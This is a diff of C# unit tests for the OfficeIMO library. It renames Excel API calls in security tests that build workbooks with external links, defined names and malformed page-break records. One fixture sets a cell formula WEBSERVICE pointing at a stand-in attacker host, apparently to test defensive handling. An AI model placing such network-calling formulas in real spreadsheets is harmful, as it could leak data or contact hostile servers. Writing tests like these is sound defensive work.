@@ -13,7 +13,7 @@ namespace OfficeIMO.Tests {
             string targetPath = Path.Combine(_directoryWithFiles, "SecurityBatch08.FormulaTarget.xlsx");
 
             using (var source = ExcelDocument.Create(sourcePath)) {
-                source.AddSheet("Source").Cell(1, 1).SetFormula("WEBSERVICE(\"https://attacker.invalid/\")");
+                source.AddSheet("Source").Cell(1, 1).Formula("WEBSERVICE(\"https://attacker.invalid/\")");
                 source.Save();
             }
 
@@ -47,10 +47,10 @@ namespace OfficeIMO.Tests {
 
             using (var source = ExcelDocument.Create(sourcePath)) {
                 ExcelSheet sheet = source.AddSheet("Source");
-                sheet.Cell(1, 1).SetValue("Name");
-                sheet.Cell(1, 2).SetValue("Result");
-                sheet.Cell(2, 1).SetValue("Ada");
-                sheet.Cell(2, 2).SetValue(7);
+                sheet.Cell(1, 1).Value("Name");
+                sheet.Cell(1, 2).Value("Result");
+                sheet.Cell(2, 1).Value("Ada");
+                sheet.Cell(2, 2).Value(7);
                 sheet.AddTable("A1:B2", hasHeader: true, name: "CalculatedResults", OfficeIMO.Excel.ExcelTableStyle.TableStyleMedium2);
                 source.Save();
             }
@@ -80,7 +80,7 @@ namespace OfficeIMO.Tests {
             string targetPath = Path.Combine(_directoryWithFiles, "SecurityBatch08.ExternalTarget.xlsx");
 
             using (var source = ExcelDocument.Create(sourcePath)) {
-                source.AddSheet("External").Cell(1, 1).SetFormula("[1]Sheet1!A1");
+                source.AddSheet("External").Cell(1, 1).Formula("[1]Sheet1!A1");
                 source.Save();
             }
 
@@ -101,7 +101,7 @@ namespace OfficeIMO.Tests {
             string targetPath = Path.Combine(_directoryWithFiles, "SecurityBatch08.NamesTarget.xlsx");
 
             using (var source = ExcelDocument.Create(sourcePath)) {
-                source.AddSheet("Names").Cell(1, 1).SetFormula("NameOne");
+                source.AddSheet("Names").Cell(1, 1).Formula("NameOne");
                 source.Save();
             }
 
@@ -127,8 +127,8 @@ namespace OfficeIMO.Tests {
             string targetPath = Path.Combine(_directoryWithFiles, "SecurityBatch08.MergeNamesTarget.xlsx");
 
             using (var source = ExcelDocument.Create(sourcePath)) {
-                source.AddSheet("First").Cell(1, 1).SetFormula("FirstName");
-                source.AddSheet("Second").Cell(1, 1).SetFormula("ThirdName");
+                source.AddSheet("First").Cell(1, 1).Formula("FirstName");
+                source.AddSheet("Second").Cell(1, 1).Formula("ThirdName");
                 source.Save();
             }
 
@@ -155,8 +155,8 @@ namespace OfficeIMO.Tests {
             string targetPath = Path.Combine(_directoryWithFiles, "SecurityBatch08.LocalNamesTarget.xlsx");
 
             using (var source = ExcelDocument.Create(sourcePath)) {
-                source.AddSheet("First").Cell(1, 1).SetFormula("Rate");
-                source.AddSheet("Second").Cell(1, 1).SetValue(2);
+                source.AddSheet("First").Cell(1, 1).Formula("Rate");
+                source.AddSheet("Second").Cell(1, 1).Value(2);
                 source.Save();
             }
 
@@ -180,8 +180,8 @@ namespace OfficeIMO.Tests {
             string targetPath = Path.Combine(_directoryWithFiles, "SecurityBatch08.QualifiedLocalNameTarget.xlsx");
 
             using (var source = ExcelDocument.Create(sourcePath)) {
-                source.AddSheet("First").Cell(1, 1).SetFormula("Second!Rate");
-                source.AddSheet("Second").Cell(1, 1).SetValue(2);
+                source.AddSheet("First").Cell(1, 1).Formula("Second!Rate");
+                source.AddSheet("Second").Cell(1, 1).Value(2);
                 source.Save();
             }
 
@@ -212,8 +212,8 @@ namespace OfficeIMO.Tests {
 
             using (var source = ExcelDocument.Create(sourcePath)) {
                 ExcelSheet sheet = source.AddSheet("Rows");
-                sheet.Cell(1, 1).SetValue("safe");
-                sheet.Cell(1, 1).SetBold(true);
+                sheet.Cell(1, 1).Value("safe");
+                sheet.Cell(1, 1).Bold(true);
                 source.Save();
             }
 
@@ -253,7 +253,7 @@ namespace OfficeIMO.Tests {
             using var stream = new MemoryStream();
             using ExcelDocument created = ExcelDocument.Create(stream);
             ExcelSheet createdSheet = created.AddSheet("Rules");
-            createdSheet.Cell(1, 1).SetValue(DateTime.Today);
+            createdSheet.Cell(1, 1).Value(DateTime.Today);
             createdSheet.Range("A1").ConditionalFormat().TimePeriod(ExcelConditionalTimePeriod.Today, fillColor: global::OfficeIMO.OfficeColor.Parse("C6EFCE"));
 
             using ExcelDocument document = SdkPackageSnapshot.EditAndLoad(created, package => {
@@ -275,7 +275,7 @@ namespace OfficeIMO.Tests {
             ExcelSheet sheet = document.AddSheet("Pages");
             for (int row = 1; row <= 4; row++) {
                 for (int column = 1; column <= 4; column++) {
-                    sheet.Cell(row, column).SetValue(row * column);
+                    sheet.Cell(row, column).Value(row * column);
                 }
             }
 
@@ -294,7 +294,7 @@ namespace OfficeIMO.Tests {
         public void Test_PageBreakImageExportBoundsMalformedRecordInspection() {
             using var stream = new MemoryStream();
             using ExcelDocument created = ExcelDocument.Create(stream);
-            created.AddSheet("Pages").Cell(1, 1).SetValue("safe");
+            created.AddSheet("Pages").Cell(1, 1).Value("safe");
             var rowBreaks = new RowBreaks();
             for (uint index = 0; index < 65U; index++) {
                 rowBreaks.Append(new Break {
